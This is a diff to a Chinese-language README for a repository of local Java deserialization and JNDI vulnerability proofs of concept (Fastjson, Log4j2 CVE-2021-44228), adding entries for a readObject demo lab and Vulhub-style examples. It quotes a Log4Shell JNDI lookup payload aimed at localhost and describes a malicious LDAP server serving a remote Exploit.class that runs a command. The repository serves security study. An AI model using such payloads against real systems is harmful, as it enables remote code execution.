@@ -2,10 +2,12 @@
 
 本仓库用于本地调试和学习常见的 Java 反序列化 / JNDI 相关漏洞 PoC。
 
-目前包含两类实验工程：
+目前包含三类实验工程：
 
 - `fastjson-vul`：Fastjson 反序列化链本地 PoC（JdbcRowSetImpl + JNDI、TemplatesImpl 等）
-- `apache-log4j-poc`（暂存于本地路径，仅代码示例）：Log4j2 JNDI RCE（CVE-2021-44228）本地 PoC
+- `apache-log4j-poc`：Log4j2 JNDI RCE（CVE-2021-44228）本地 PoC
+- `java-deserialization-readobject-lab`：**原生 `ObjectInputStream.readObject` 机制**演示（与 JNDI Reference 链路对照，无 gadget）
+- `vulhub-examples/`：与 [Vulhub](https://github.com/vulhub/vulhub) 目录结构对照的**独立学习工程**（见该目录下 `README.md`）。其中 `fastjson/1.2.24-rce/java-cc` 为 Commons Collections 链式调用与触发器演示代码。
 
 > 仅供安全学习与自测使用，严禁在未授权环境中利用。
 
@@ -27,6 +29,9 @@
   - `Log4J.java`：`logger.error("${jndi:ldap://127.0.0.1:7912/test}")` 为入口。
   - `LDAPRefServer.java`：使用 UnboundID 起恶意 LDAP，返回带 `javaCodeBase` / `javaFactory=Exploit` 的引用，指向 HTTP 上的 `Exploit.class`。
   - `Exploit.java`：在 `static {}` 中调用 `Runtime.getRuntime().exec("calc")` 作为 RCE 效果演示。
+
+- `java-deserialization-readobject-lab/`  
+  **非 Reference**：演示 `ObjectOutputStream` → 字节 → `ObjectInputStream.readObject()`，以及自定义 `readObject` 钩子；与「JNDI + Reference + HTTP `.class`」对照学习。运行：`cd java-deserialization-readobject-lab && mvn -q compile exec:java`。
 
 ### 环境要求（建议）
 
